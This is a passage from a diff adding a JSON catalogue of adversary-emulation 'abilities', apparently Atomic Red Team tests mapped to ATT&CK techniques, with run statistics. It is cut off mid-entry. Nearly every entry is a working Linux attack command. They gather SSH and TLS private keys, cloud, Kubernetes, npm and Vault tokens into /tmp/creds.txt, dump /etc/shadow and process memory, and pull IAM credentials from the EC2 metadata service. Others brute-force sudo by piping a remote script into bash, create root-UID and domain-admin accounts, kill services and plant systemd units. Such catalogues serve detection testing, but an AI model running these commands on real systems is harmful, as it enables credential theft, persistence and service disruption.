+    "credential-access"
+   ],
+   "weight": 1.0,
+   "observed": {
+    "ok": 0,
+    "failed": 1,
+    "ran_invisible": 0
+   }
+  },
+  {
+   "ability_id": "ec2682d28d705977e18fe39fbcbe1286",
+   "name": "Find Kubernetes cluster configuration files",
+   "technique_id": "T1552.001",
+   "technique_name": "Unsecured Credentials: Credentials In Files",
+   "command": "find /root -path '*/.kube/config' -type f -exec sh -c 'echo \"=== $1 ===\" >> /tmp/creds.txt; cat \"$1\" >> /tmp/creds.txt' _ {} \\; 2>/dev/null; find /etc/kubernetes -name '*.conf' -type f -exec sh -c 'echo \"=== $1 ===\" >> /tmp/creds.txt; cat \"$1\" >> /tmp/creds.txt' _ {} \\; 2>/dev/null",
+   "tactics": [
+    "credential-access"
+   ],
+   "weight": 1.0
+  },
+  {
+   "ability_id": "31d2187fd02f8b945df01aa18f812a6a",
+   "name": "SSH Credential Stuffing From Linux",
+   "technique_id": "T1110.004",
+   "technique_name": "Brute Force: Credential Stuffing",
+   "command": "cp \"$PathToAtomicsFolder/T1110.004/src/credstuffuserpass.txt\" /tmp/; for unamepass in $(cat /tmp/credstuffuserpass.txt);do sshpass -p `echo $unamepass | cut -d\":\" -f2` ssh -o 'StrictHostKeyChecking=no' `echo $unamepass | cut -d\":\" -f1`@localhost;done",
+   "tactics": [
+    "credential-access"
+   ],
+   "weight": 1.0
+  },
+  {
+   "ability_id": "84dfe9e96b90f9a370214b43a4f8e40f",
+   "name": "Dump GitHub Actions Runner Environment Variables from procfs",
+   "technique_id": "T1552.001",
+   "technique_name": "Unsecured Credentials: Credentials In Files",
+   "command": "for pid in $(pgrep -f 'Runner.Worker|Runner.Listener|runsvc|run.sh' 2>/dev/null); do tr '\\0' '\\n' < /proc/$pid/environ 2>/dev/null | grep -iE 'env|ssh'; done",
+   "tactics": [
+    "credential-access"
+   ],
+   "weight": 1.0,
+   "observed": {
+    "ok": 0,
+    "failed": 1,
+    "ran_invisible": 1
+   }
+  },
+  {
+   "ability_id": "b58e30e694ba888aac7bc36f994f3c4a",
+   "name": "Find Kubernetes user configuration files",
+   "technique_id": "T1552.001",
+   "technique_name": "Unsecured Credentials: Credentials In Files",
+   "command": "find / -path '*/.kube/config' -type f -exec sh -c 'echo \"=== $1 ===\" >> /tmp/creds.txt; cat \"$1\" >> /tmp/creds.txt' _ {} \\; 2>/dev/null",
+   "tactics": [
+    "credential-access"
+   ],
+   "weight": 1.0,
+   "observed": {
+    "ok": 0,
+    "failed": 1,
+    "ran_invisible": 0
+   }
+  },
+  {
+   "ability_id": "809ace272fa2c40b455941ff4a18674e",
+   "name": "Find npm registry credential files",
+   "technique_id": "T1552.001",
+   "technique_name": "Unsecured Credentials: Credentials In Files",
+   "command": "find / -name '.npmrc' -type f -exec sh -c 'echo \"=== $1 ===\" >> /tmp/creds.txt; cat \"$1\" >> /tmp/creds.txt' _ {} \\; 2>/dev/null",
+   "tactics": [
+    "credential-access"
+   ],
+   "weight": 1.0,
+   "observed": {
+    "ok": 0,
+    "failed": 1,
+    "ran_invisible": 1
+   }
+  },
+  {
+   "ability_id": "09dff5368445fbb611a0fed711578a3e",
+   "name": "Search for Git Credential Files",
+   "technique_id": "T1552.001",
+   "technique_name": "Unsecured Credentials: Credentials In Files",
+   "command": "find / -name '.git-credentials' -type f -exec sh -c 'echo \"=== $1 ===\" >> /tmp/creds.txt; cat \"$1\" >> /tmp/creds.txt' _ {} \\; 2>/dev/null",
+   "tactics": [
+    "credential-access"
+   ],
+   "weight": 1.0,
+   "observed": {
+    "ok": 0,
+    "failed": 1,
+    "ran_invisible": 1
+   }
+  },
+  {
+   "ability_id": "1d6526136ce6998ddb48511587e8ffe6",
+   "name": "Copy the users GnuPG directory with rsync",
+   "technique_id": "T1552.004",
+   "technique_name": "Unsecured Credentials: Private Keys",
+   "command": "mkdir /tmp/GnuPG; find / -type d -name '.gnupg' 2>/dev/null -exec rsync -Rr {} /tmp/GnuPG \\;; exit 0",
+   "tactics": [
+    "credential-access"
+   ],
+   "weight": 1.0,
+   "observed": {
+    "ok": 2,
+    "failed": 0,
+    "ran_invisible": 2
+   }
+  },
+  {
+   "ability_id": "3b3fc24d410f4b700f3a1aba48b76532",
+   "name": "Dump individual process memory with Python (Local)",
+   "technique_id": "T1003.007",
+   "technique_name": "OS Credential Dumping: Proc Filesystem",
+   "command": "sh /tmp/T1003.007.sh; PID=$(pgrep -n -f \"T1003.007\"); PYTHON=$(which python || which python3 || which python2); $PYTHON b6df1a_dump_heap.py $PID /tmp/T1003.007.bin; grep -i \"PASS\" \"/tmp/T1003.007.bin\"",
+   "tactics": [
+    "credential-access"
+   ],
+   "weight": 1.0
+  },
+  {
+   "ability_id": "076ce07e755915250b7d1af352c75aa0",
+   "name": "Copy Private SSH Keys with CP",
+   "technique_id": "T1552.004",
+   "technique_name": "Unsecured Credentials: Private Keys",
+   "command": "mkdir /tmp/art-staging; find / -name id_rsa 2>/dev/null -exec cp --parents {} /tmp/art-staging \\;; exit 0",
+   "tactics": [
+    "credential-access"
+   ],
+   "weight": 1.0
+  },
+  {
+   "ability_id": "3f4dd4cffe51d21011fbe98bd2c00c09",
+   "name": "SUDO Brute Force - Redhat",
+   "technique_id": "T1110.001",
+   "technique_name": "Brute Force: Password Guessing",
+   "command": "useradd -G wheel -s /bin/bash -p $(openssl passwd -1 password123) art; su art; cd /tmp; curl -s https://raw.githubusercontent.com/redcanaryco/atomic-red-team/master/atomics/T1110.001/src/sudo_bruteforce.sh |bash",
+   "tactics": [
+    "credential-access"
+   ],
+   "weight": 1.0,
+   "observed": {
+    "ok": 2,
+    "failed": 0,
+    "ran_invisible": 2
+   }
+  },
+  {
+   "ability_id": "1a877cae5bfda737bd8c362423d1b8e3",
+   "name": "Cat the contents of a Kubernetes service account token file",
+   "technique_id": "T1552.007",
+   "technique_name": "Unsecured Credentials: Container API",
+   "command": "kubectl --context kind-atomic-cluster exec atomic-pod -- cat /run/secrets/kubernetes.io/serviceaccount/token",
+   "tactics": [
+    "credential-access"
+   ],
+   "weight": 0.0,
+   "observed": {
+    "ok": 0,
+    "failed": 3,
+    "ran_invisible": 3
+   }
+  },
+  {
+   "ability_id": "cdd8e787d4f5998f25c35060bc545a36",
+   "name": "Find GCP credentials",
+   "technique_id": "T1552.001",
+   "technique_name": "Unsecured Credentials: Credentials In Files",
+   "command": "find / -path '*/.config/gcloud/credentials.db' -type f -exec sh -c 'echo \"=== $1 ===\" >> /tmp/creds.txt; cat \"$1\" >> /tmp/creds.txt' _ {} \\; 2>/dev/null",
+   "tactics": [
+    "credential-access"
+   ],
+   "weight": 0.0,
+   "observed": {
+    "ok": 0,
+    "failed": 4,
+    "ran_invisible": 3
+   }
+  },
+  {
+   "ability_id": "6f973bfa1928900fec9e0918e0deefa5",
+   "name": "Find Azure credentials",
+   "technique_id": "T1552.001",
+   "technique_name": "Unsecured Credentials: Credentials In Files",
+   "command": "find / -path '*/.azure/msal_token_cache.json' -type f -exec sh -c 'echo \"=== $1 ===\" >> /tmp/creds.txt; cat \"$1\" >> /tmp/creds.txt' _ {} \\; 2>/dev/null",
+   "tactics": [
+    "credential-access"
+   ],
+   "weight": 1.0,
+   "observed": {
+    "ok": 0,
+    "failed": 1,
+    "ran_invisible": 1
+   }
+  },
+  {
+   "ability_id": "f719ab115d36aedea4b6704f111467ff",
+   "name": "Access /etc/{shadow,passwd,master.passwd} with shell builtins",
+   "technique_id": "T1003.008",
+   "technique_name": "OS Credential Dumping: /etc/passwd and /etc/shadow",
+   "command": "testcat(){ (while read line; do echo $line >> /tmp/T1003.008.txt; done < $1) }; [ \"$(uname)\" = 'FreeBSD' ] && testcat /etc/master.passwd; testcat /etc/passwd; testcat /etc/shadow",
+   "tactics": [
+    "credential-access"
+   ],
+   "weight": 1.0,
+   "observed": {
+    "ok": 2,
+    "failed": 0,
+    "ran_invisible": 2
+   }
+  },
+  {
+   "ability_id": "42f76c44a6c527e0252bf211c4605a3d",
+   "name": "Find system database configuration files",
+   "technique_id": "T1552.001",
+   "technique_name": "Unsecured Credentials: Credentials In Files",
+   "command": "find /etc/mysql -name 'my.cnf' -type f -exec sh -c 'echo \"=== $1 ===\" >> /tmp/creds.txt; cat \"$1\" >> /tmp/creds.txt' _ {} \\; 2>/dev/null; find /etc/redis -name 'redis.conf' -type f -exec sh -c 'echo \"=== $1 ===\" >> /tmp/creds.txt; cat \"$1\" >> /tmp/creds.txt' _ {} \\; 2>/dev/null",
+   "tactics": [
+    "credential-access"
+   ],
+   "weight": 1.0
+  },
+  {
+   "ability_id": "3e080a0d198da5999fb2c8b4e840c612",
+   "name": "Enumerate WireGuard interface credentials with wg showconf",
+   "technique_id": "T1552.004",
+   "technique_name": "Unsecured Credentials: Private Keys",
+   "command": "for iface in $(wg show interfaces); do wg showconf \"$iface\"; done",
+   "tactics": [
+    "credential-access"
+   ],
+   "weight": 1.0
+  },
+  {
+   "ability_id": "7ebb5a494792ec4b5864bd3955d1c57a",
+   "name": "Find AWS credentials",
+   "technique_id": "T1552.001",
+   "technique_name": "Unsecured Credentials: Credentials In Files",
+   "command": "find / -path '*/.aws/credentials' -type f 2>/dev/null",
+   "tactics": [
+    "credential-access"
+   ],
+   "weight": 1.0
+  },
+  {
+   "ability_id": "5b944725abb0f4bc1e43ff11adfe6645",
+   "name": "Extract passwords with grep",
+   "technique_id": "T1552.001",
+   "technique_name": "Unsecured Credentials: Credentials In Files",
+   "command": "grep -ri password /; exit 0",
+   "tactics": [
+    "credential-access"
+   ],
+   "weight": 0.0,
+   "observed": {
+    "ok": 0,
+    "failed": 2,
+    "ran_invisible": 0
+   }
+  },
+  {
+   "ability_id": "6d82af71bbf10322a81ee3ccf53e9833",
+   "name": "Find TLS private key files",
+   "technique_id": "T1552.004",
+   "technique_name": "Unsecured Credentials: Private Keys",
+   "command": "for file_extension in *.key *.pem *.p12 *.pfx; do find / -name \"$file_extension\" -type f -exec sh -c 'echo \"=== $1 ===\" >> /tmp/creds.txt; cat \"$1\" >> /tmp/creds.txt' _ {} \\; 2>/dev/null; done",
+   "tactics": [
+    "credential-access"
+   ],
+   "weight": 1.0,
+   "observed": {
+    "ok": 0,
+    "failed": 1,
+    "ran_invisible": 0
+   }
+  },
+  {
+   "ability_id": "ae1d01fc357e20d70b7929f9599976d9",
+   "name": "Find OCI credentials",
+   "technique_id": "T1552.001",
+   "technique_name": "Unsecured Credentials: Credentials In Files",
+   "command": "find //.oci/sessions -name \"token\" -type f 2>/dev/null",
+   "tactics": [
+    "credential-access"
+   ],
+   "weight": 0.0,
+   "observed": {
+    "ok": 0,
+    "failed": 2,
+    "ran_invisible": 2
+   }
+  },
+  {
+   "ability_id": "0002f618b24eed92766fc69b321dd603",
+   "name": "Find HashiCorp Vault token files",
+   "technique_id": "T1552.001",
+   "technique_name": "Unsecured Credentials: Credentials In Files",
+   "command": "find / -name '.vault-token' -type f -exec sh -c 'echo \"=== $1 ===\" >> /tmp/creds.txt; cat \"$1\" >> /tmp/creds.txt' _ {} \\; 2>/dev/null",
+   "tactics": [
+    "credential-access"
+   ],
+   "weight": 1.0,
+   "observed": {
+    "ok": 0,
+    "failed": 1,
+    "ran_invisible": 1
+   }
+  },
+  {
+   "ability_id": "851e71be45b31965ee6b4eb23674ab27",
+   "name": "Search Through sh History",
+   "technique_id": "T1552.003",
+   "technique_name": "Unsecured Credentials: Shell History",
+   "command": "cat ~/.history | grep -e '-p ' -e 'pass' -e 'ssh' > ~/loot.txt",
+   "tactics": [
+    "credential-access"
+   ],
+   "weight": 0.0,
+   "observed": {
+    "ok": 0,
+    "failed": 2,
+    "ran_invisible": 2
+   }
+  },
+  {
+   "ability_id": "06d147588b53c3974ad812c871627b3e",
+   "name": "Find and Access Github Credentials",
+   "technique_id": "T1552.001",
+   "technique_name": "Unsecured Credentials: Credentials In Files",
+   "command": "find / -name '.netrc' -type f -exec sh -c 'echo \"=== $1 ===\" >> /tmp/creds.txt; cat \"$1\" >> /tmp/creds.txt' _ {} \\; 2>/dev/null",
+   "tactics": [
+    "credential-access"
+   ],
+   "weight": 1.0,
+   "observed": {
+    "ok": 0,
+    "failed": 1,
+    "ran_invisible": 1
+   }
+  },
+  {
+   "ability_id": "667c55b1dc790302bc41606dbfa951aa",
+   "name": "AWS - Retrieve EC2 IAM Role Credentials via IMDSv2",
+   "technique_id": "T1552.005",
+   "technique_name": "Unsecured Credentials: Cloud Instance Metadata API",
+   "command": "token=$(curl -s --connect-timeout 2 -m 5 -X PUT \"http://169.254.169.254/latest/api/token\" -H \"X-aws-ec2-metadata-token-ttl-seconds: 21600\"); role=$(curl -s --connect-timeout 2 -m 5 -H \"X-aws-ec2-metadata-token: $token\" \"http://169.254.169.254/latest/meta-data/iam/security-credentials/\"); curl -s --connect-timeout 2 -m 5 -H \"X-aws-ec2-metadata-token: $token\" \"http://169.254.169.254/latest/meta-data/iam/security-credentials/$role\" -o \"/tmp/T1552.005_aws_imds_creds.json\"; if [ -s \"/tmp/T1552.005_aws_imds_creds.json\" ]; then cat \"/tmp/T1552.005_aws_imds_creds.json\"; else echo \"No IAM credentials returned (host is not an EC2 instance with an attached role)\"; fi",
+   "tactics": [
+    "credential-access"
+   ],
+   "weight": 1.0
+  },
+  {
+   "ability_id": "af30d8506a8aba7a022b687261d22541",
+   "name": "Access /etc/shadow (Local)",
+   "technique_id": "T1003.008",
+   "technique_name": "OS Credential Dumping: /etc/passwd and /etc/shadow",
+   "command": "sudo cat /etc/shadow > /tmp/T1003.008.txt; cat /tmp/T1003.008.txt",
+   "tactics": [
+    "credential-access"
+   ],
+   "weight": 1.0,
+   "observed": {
+    "ok": 1,
+    "failed": 0,
+    "ran_invisible": 1
+   }
+  },
+  {
+   "ability_id": "f274baf2c18040f1e1bff75978b8c7b2",
+   "name": "Find .env Files Containing Application Credentials",
+   "technique_id": "T1552.001",
+   "technique_name": "Unsecured Credentials: Credentials In Files",
+   "command": "find /home /Users /root /opt /srv /var/www /app /data /var/lib /tmp -maxdepth 6 -name \".env*\" -type f -exec sh -c 'echo \"=== $1 ===\" >> /tmp/creds.txt; cat \"$1\" >> /tmp/creds.txt' _ {} \\; 2>/dev/null",
+   "tactics": [
+    "credential-access"
+   ],
+   "weight": 0.0,
+   "observed": {
+    "ok": 0,
+    "failed": 2,
+    "ran_invisible": 2
+   }
+  },
+  {
+   "ability_id": "f4dac543bf0d8241df7f584ad501bbd7",
+   "name": "Copy Private SSH Keys with rsync",
+   "technique_id": "T1552.004",
+   "technique_name": "Unsecured Credentials: Private Keys",
+   "command": "mkdir /tmp/art-staging; find / -name id_rsa 2>/dev/null -exec rsync -R {} /tmp/art-staging \\;; exit 0",
+   "tactics": [
+    "credential-access"
+   ],
+   "weight": 1.0,
+   "observed": {
+    "ok": 1,
+    "failed": 0,
+    "ran_invisible": 1
+   }
+  },
+  {
+   "ability_id": "5f5d7dcb934bdd130759612f38e33f60",
+   "name": "Access /etc/{shadow,passwd,master.passwd} with a standard bin that's not cat",
+   "technique_id": "T1003.008",
+   "technique_name": "OS Credential Dumping: /etc/passwd and /etc/shadow",
+   "command": "unamestr=$(uname); if [ \"$unamestr\" = 'Linux' ]; then echo -e \"e /etc/passwd\\n,p\\ne /etc/shadow\\n,p\\n\" | ed > /tmp/T1003.008.txt; elif [ \"$unamestr\" = 'FreeBSD' ]; then echo -e \"e /etc/passwd\\n,p\\ne /etc/master.passwd\\n,p\\ne /etc/shadow\\n,p\\n\" | ed > /tmp/T1003.008.txt; fi",
+   "tactics": [
+    "credential-access"
+   ],
+   "weight": 0.0,
+   "observed": {
+    "ok": 0,
+    "failed": 3,
+    "ran_invisible": 3
+   }
+  },
+  {
+   "ability_id": "3069ebd457eeb3549909c422f846e666",
+   "name": "Find Docker credentials",
+   "technique_id": "T1552.001",
+   "technique_name": "Unsecured Credentials: Credentials In Files",
+   "command": "find / -path '*/.docker/config.json' -type f -exec sh -c 'echo \"=== $1 ===\" >> /tmp/creds.txt; cat \"$1\" >> /tmp/creds.txt' _ {} \\; 2>/dev/null",
+   "tactics": [
+    "credential-access"
+   ],
+   "weight": 1.0,
+   "observed": {
+    "ok": 0,
+    "failed": 1,
+    "ran_invisible": 1
+   }
+  },
+  {
+   "ability_id": "e05bc86fbf7221f09ec13113f1292a15",
+   "name": "SUDO Brute Force - Debian",
+   "technique_id": "T1110.001",
+   "technique_name": "Brute Force: Password Guessing",
+   "command": "useradd -G sudo -s /bin/bash -p $(openssl passwd -1 password123) art; su -c \"cd /tmp; curl -s https://raw.githubusercontent.com/redcanaryco/atomic-red-team/master/atomics/T1110.001/src/sudo_bruteforce.sh | bash\" art",
+   "tactics": [
+    "credential-access"
+   ],
+   "weight": 1.0,
+   "observed": {
+    "ok": 1,
+    "failed": 0,
+    "ran_invisible": 1
+   }
+  },
+  {
+   "ability_id": "2966a5fc825f509f4adff7b855e26574",
+   "name": "Dump individual process memory with sh (Local)",
+   "technique_id": "T1003.007",
+   "technique_name": "OS Credential Dumping: Proc Filesystem",
+   "command": "sh /tmp/T1003.007.sh; PID=$(pgrep -n -f \"T1003.007\"); HEAP_MEM=$(grep -E \"^[0-9a-f-]* r\" /proc/\"$PID\"/maps | grep heap | cut -d' ' -f 1); MEM_START=$(echo $((0x$(echo \"$HEAP_MEM\" | cut -d\"-\" -f1)))); MEM_STOP=$(echo $((0x$(echo \"$HEAP_MEM\" | cut -d\"-\" -f2)))); MEM_SIZE=$(echo $((0x$MEM_STOP-0x$MEM_START))); dd if=/proc/\"${PID}\"/mem of=\"/tmp/T1003.007.bin\" ibs=1 skip=\"$MEM_START\" count=\"$MEM_SIZE\"; grep -i \"PASS\" \"/tmp/T1003.007.bin\"",
+   "tactics": [
+    "credential-access"
+   ],
+   "weight": 1.0,
+   "observed": {
+    "ok": 0,
+    "failed": 1,
+    "ran_invisible": 1
+   }
+  },
+  {
+   "ability_id": "73af36427503b57d3e984b7abe706745",
+   "name": "Search Through Bash History",
+   "technique_id": "T1552.003",
+   "technique_name": "Unsecured Credentials: Shell History",
+   "command": "cat ~/.bash_history | grep -e '-p ' -e 'pass' -e 'ssh' > /tmp/loot.txt",
+   "tactics": [
+    "credential-access"
+   ],
+   "weight": 0.0,
+   "observed": {
+    "ok": 0,
+    "failed": 2,
+    "ran_invisible": 2
+   }
+  },
+  {
+   "ability_id": "51ee5a838fbe19916d771bb6636c8560",
+   "name": "KeePass Database Discovery on Linux",
+   "technique_id": "T1555.005",
+   "technique_name": "Credentials from Password Stores: Password Managers",
+   "command": "mkdir -p \"/tmp/atomic_t1555_005\" && touch \"/tmp/atomic_t1555_005/passwords.kdbx\"; echo \"Searching for KeePass databases in /tmp/atomic_t1555_005...\"; find \"/tmp/atomic_t1555_005\" \\( -name \"*.kdbx\" -o -name \"*.kdb\" \\) -print 2>/dev/null",
+   "tactics": [
+    "credential-access"
+   ],
+   "weight": 1.0
+  },
+  {
+   "ability_id": "28349c34320fef8a7be761003432f1cb",
+   "name": "Discover Private SSH Keys",
+   "technique_id": "T1552.004",
+   "technique_name": "Unsecured Credentials: Private Keys",
+   "command": "find / -name \"id_rsa\" -type f -exec sh -c 'echo \"=== $1 ===\" >> /tmp/creds.txt; cat \"$1\" >> /tmp/creds.txt' _ {} \\; 2>/dev/null; exit 0",
+   "tactics": [
+    "credential-access"
+   ],
+   "weight": 1.0,
+   "observed": {
+    "ok": 1,
+    "failed": 0,
+    "ran_invisible": 1
+   }
+  },
+  {
+   "ability_id": "2970f97e37b1fa254a200ede5dd28f76",
+   "name": "Access Drone CI Config File",
+   "technique_id": "T1552.001",
+   "technique_name": "Unsecured Credentials: Credentials In Files",
+   "command": "find / -name '.drone.yml' -type f -exec sh -c 'echo \"=== $1 ===\" >> /tmp/creds.txt; cat \"$1\" >> /tmp/creds.txt' _ {} \\; 2>/dev/null",
+   "tactics": [
+    "credential-access"
+   ],
+   "weight": 0.0,
+   "observed": {
+    "ok": 0,
+    "failed": 2,
+    "ran_invisible": 2
+   }
+  },
+  {
+   "ability_id": "0e5730f670555b9dba829f3d90cbd445",
+   "name": "Change User Password via passwd",
+   "technique_id": "T1531",
+   "technique_name": "Account Access Removal",
+   "command": "passwd ARTUser #enter admin password > enter new password > confirm new password",
+   "tactics": [
+    "impact"
+   ],
+   "weight": 0.0,
+   "observed": {
+    "ok": 0,
+    "failed": 6,
+    "ran_invisible": 6
+   }
+  },
+  {
+   "ability_id": "bcc67122a69408571bad21d170af03d2",
+   "name": "Linux - Stop service by killing process using pkill",
+   "technique_id": "T1489",
+   "technique_name": "Service Stop",
+   "command": "sudo pkill -SIGTERM ^cron$",
+   "tactics": [
+    "impact"
+   ],
+   "weight": 1.0,
+   "observed": {
+    "ok": 21,
+    "failed": 6,
+    "ran_invisible": 6
+   }
+  },
+  {
+   "ability_id": "a1e86936bf58d350d54ae3e087936319",
+   "name": "Linux - Stop service using systemctl",
+   "technique_id": "T1489",
+   "technique_name": "Service Stop",
+   "command": "sudo systemctl stop cron",
+   "tactics": [
+    "impact"
+   ],
+   "weight": 0.0,
+   "observed": {
+    "ok": 0,
+    "failed": 4,
+    "ran_invisible": 2
+   }
+  },
+  {
+   "ability_id": "591d57b85ed0db7c46a47aed2f22bfed",
+   "name": "Linux - Stop service by killing process using kill",
+   "technique_id": "T1489",
+   "technique_name": "Service Stop",
+   "command": "sudo kill -SIGTERM $(pgrep cron)",
+   "tactics": [
+    "impact"
+   ],
+   "weight": 1.0,
+   "observed": {
+    "ok": 22,
+    "failed": 1,
+    "ran_invisible": 7
+   }
+  },
+  {
+   "ability_id": "257fcac0f3e13b9c2ebbcee684c8b93c",
+   "name": "Linux - Stop service by killing process using killall",
+   "technique_id": "T1489",
+   "technique_name": "Service Stop",
+   "command": "sudo killall -SIGTERM cron",
+   "tactics": [
+    "impact"
+   ],
+   "weight": 0.0,
+   "observed": {
+    "ok": 0,
+    "failed": 23,
+    "ran_invisible": 23
+   }
+  },
+  {
+   "ability_id": "8c98445b616b61b08219d0a361424cd2",
+   "name": "Abuse of linux magic system request key for Send a SIGTERM to all processes",
+   "technique_id": "T1489",
+   "technique_name": "Service Stop",
+   "command": "echo \"e\" > /proc/sysrq-trigger",
+   "tactics": [
+    "impact"
+   ],
+   "weight": 0.0,
+   "observed": {
+    "ok": 0,
+    "failed": 5,
+    "ran_invisible": 5
+   }
+  },
+  {
+   "ability_id": "e5d6ce329c91d382aaa32b4915927cc7",
+   "name": "Active Directory Create Admin Account",
+   "technique_id": "T1136.002",
+   "technique_name": "Create Account: Domain Account",
+   "command": "echo \"dn: CN=Admin User,CN=Users,DC=example,DC=test\\nchangetype: add\\nobjectClass: top\\nobjectClass: person\\nobjectClass: organizationalPerson\\nobjectClass: user\\ncn: Admin User\\nsn: User\\ngivenName: Atomic User\\nuserPrincipalName: adminuser@example.test\\nsAMAccountName: adminuser\\nuserAccountControl: 512\\nuserPassword: {CLEARTEXT}s3CureP4ssword123!\\nmemberOf: CN=Domain Admins,CN=Users,DC=example,DC=test\" > tempadmin.ldif; echo ldapadd -H ldap://example.test:389 -x -D admin@example.test -w s3CurePssw0rD! -f tempadmin.ldif; ldapadd -H ldap://example.test:389 -x -D admin@example.test -w s3CurePssw0rD! -f tempadmin.ldif",
+   "tactics": [
+    "persistence"
+   ],
+   "weight": 0.0,
+   "observed": {
+    "ok": 0,
+    "failed": 3,
+    "ran_invisible": 3
+   }
+  },
+  {
+   "ability_id": "d9eaee9a1d1851fa44d69442f0bb3fe0",
+   "name": "Create a user account on a Linux system",
+   "technique_id": "T1136.001",
+   "technique_name": "Create Account: Local Account",
+   "command": "useradd -M -N -r -s /bin/bash -c evil_account evil_user",
+   "tactics": [
+    "persistence"
+   ],
+   "weight": 1.0,
+   "observed": {
+    "ok": 6,
+    "failed": 0,
+    "ran_invisible": 0
+   }
+  },
+  {
+   "ability_id": "cbaeea20cd3e11d2bf3512f91b155410",
+   "name": "Create a new user in Linux with `root` UID and GID.",
+   "technique_id": "T1136.001",
+   "technique_name": "Create Account: Local Account",
+   "command": "useradd -g 0 -M -d /root -s /bin/bash butter; if [ $(cat /etc/os-release | grep -i 'Name=\"ubuntu\"') ]; then echo \"butter:BetterWithButter\" | sudo chpasswd; else echo \"BetterWithButter\" | passwd --stdin butter; fi;",
+   "tactics": [
+    "persistence"
+   ],
+   "weight": 1.0,
+   "observed": {
+    "ok": 3,
+    "failed": 3,
+    "ran_invisible": 0
+   }
+  },
+  {
+   "ability_id": "9c251c2eca05c93dbe27d68c2d6a3a6f",
+   "name": "Active Directory Create User Account (Non-elevated)",
+   "technique_id": "T1136.002",
+   "technique_name": "Create Account: Domain Account",
+   "command": "echo \"dn: cn=Atomic User, cn=Users,dc=example,dc=test\\nobjectClass: person\\ncn: Atomic User\\nsn: User\" > tempadmin.ldif; echo ldapadd -H ldap://example.test:389 -x -D user@example.test -w s3CurePssw0rD! -f tempadmin.ldif; ldapadd -H ldap://example.test:389 -x -D user@example.test -w s3CurePssw0rD! -f tempadmin.ldif",
+   "tactics": [
+    "persistence"
+   ],
+   "weight": 1.0
+  },
+  {
+   "ability_id": "9ea8fd92f8a5abd3ea1f4f6e3c8e4846",
+   "name": "Creating shell using cpan command",
+   "technique_id": "T1059.004",
+   "technique_name": "Command and Scripting Interpreter: Unix Shell",
+   "command": "echo '! exec \"/bin/sh &\"' | PERL_MM_USE_DEFAULT=1  cpan",
+   "tactics": [
+    "execution"
+   ],
+   "weight": 0.0,
+   "observed": {
+    "ok": 0,
+    "failed": 2,
+    "ran_invisible": 2
+   }
+  },
+  {
+   "ability_id": "dddf7fa44952db69f6fe294d41ba217b",
+   "name": "Create and Execute Bash Shell Script",
+   "technique_id": "T1059.004",
+   "technique_name": "Command and Scripting Interpreter: Unix Shell",
+   "command": "sh -c \"echo 'echo Hello from the Atomic Red Team' > /tmp/art.sh\"; sh -c \"echo 'ping -c 4 8.8.8.8' >> /tmp/art.sh\"; chmod +x /tmp/art.sh; sh /tmp/art.sh",
+   "tactics": [
+    "execution"
+   ],
+   "weight": 0.0,
+   "observed": {
+    "ok": 0,
+    "failed": 2,
+    "ran_invisible": 0
+   }
+  },
+  {
+   "ability_id": "dcd588b01852bc7a9fa73b28614898fc",
+   "name": "Obfuscated command line scripts",
+   "technique_id": "T1059.004",
+   "technique_name": "Command and Scripting Interpreter: Unix Shell",
+   "command": "[ \"$(uname)\" = 'FreeBSD' ] && encodecmd=\"b64encode -r -\" && decodecmd=\"b64decode -r\" || encodecmd=\"base64 -w 0\" && decodecmd=\"base64 -d\"; ART=$(echo -n \"id\" | $encodecmd); echo \"\\$ART=$ART\"; echo -n \"$ART\" | $decodecmd |/bin/bash; unset ART",
+   "tactics": [
+    "execution"
+   ],
+   "weight": 1.0,
+   "observed": {
+    "ok": 4,
+    "failed": 0,
+    "ran_invisible": 4
+   }
+  },
+  {
+   "ability_id": "0817b65643e36f54ad2b50a869034d4a",
+   "name": "Create and Enable a Malicious systemd Service Unit",
+   "technique_id": "T1569.003",
+   "technique_name": "System Services: Systemctl",
+   "command": "echo \"[Unit]\" > /etc/systemd/system/atomic-test.service; echo \"Description=Atomic Test Service\" >> /etc/systemd/system/atomic-test.service; echo \"After=network.target\" >> /etc/systemd/system/atomic-test.service; echo \"\" >> /etc/systemd/system/atomic-test.service; echo \"[Service]\" >> /etc/systemd/system/atomic-test.service; echo \"ExecStart=/bin/bash -c \"echo atomictest > /tmp/atomic_service_output.txt\"\" >> /etc/systemd/system/atomic-test.service; echo \"Restart=on-failure\" >> /etc/systemd/system/atomic-test.service; echo \"\" >> /etc/systemd/system/atomic-test.service; echo \"[Install]\" >> /etc/systemd/system/atomic-test.service; echo \"WantedBy=multi-user.target\" >> /etc/systemd/system/atomic-test.service; systemctl daemon-reload; systemctl enable atomic-test.service; systemctl start atomic-test.service; systemctl status atomic-test.service",
+   "tactics": [
+    "execution"
+   ],
+   "weight": 0.0,
+   "observed": {
+    "ok": 0,
+    "failed": 5,
+    "ran_invisible": 2
+   }
+  },
+  {
+   "ability_id": "d1b5680a5b21dc1e3f7e37d7e737cf46",
+   "name": "Create systemd Service Unit from /dev/shm (Unusual Location)",
+   "technique_id": "T1569.003",
+   "technique_name": "System Services: Systemctl",
+   "command": "echo \"[Unit]\" > /dev/shm/atomic_shm.service; echo \"Description=Atomic SHM Service\" >> /dev/shm/atomic_shm.service; echo \"\" >> /dev/shm/atomic_shm.service; echo \"[Service]\" >> /dev/shm/atomic_shm.service; echo \"ExecStart=/bin/bash -c \"whoami > /tmp/atomic_shm_output.txt\"\" >> /dev/shm/atomic_shm.service; echo \"\" >> /dev/shm/atomic_shm.service; echo \"[Install]\" >> /dev/shm/atomic_shm.service; echo \"WantedBy=multi-user.target\" >> /dev/shm/atomic_shm.service; systemctl link /dev/shm/atomic_shm.service; systemctl start $(basename /dev/shm/atomic_shm.service); systemctl status $(basename /dev/shm/atomic_shm.service)",
+   "tactics": [
+    "execution"
+   ],
+   "weight": 0.0,
+   "observed": {
+    "ok": 0,
+    "failed": 5,
+    "ran_invisible": 5
+   }
+  },
+  {
+   "ability_id": "c140b38346bf303a569d85c44e7bfee3",
+   "name": "Masquerade Malicious Service as Legitimate System Service",
+   "technique_id": "T1569.003",
+   "technique_name": "System Services: Systemctl",
